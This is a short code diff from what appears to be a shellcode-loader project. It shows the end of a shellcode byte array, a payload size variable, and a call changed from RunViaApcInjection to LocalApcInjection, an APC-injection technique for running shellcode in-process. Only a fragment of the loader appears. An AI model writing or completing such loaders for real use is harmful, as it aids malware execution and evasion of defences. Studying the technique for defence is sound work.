@@ -15,9 +15,8 @@ int main()
   0x89, 0xe1, 0x48, 0x83, 0xec, 0x50, 0xff, 0xd7, 0x48, 0x83, 0xc4, 0x68, 0xc3 };
 
 	SIZE_T PayloadSize  = sizeof(Shellcode);
-	HANDLE ThreadHandle = NULL;
 
-	RunViaApcInjection(Shellcode, PayloadSize, ThreadHandle);
+	LocalApcInjection(Shellcode, PayloadSize);
 
 	CHAR("Quit...");
 	getchar();
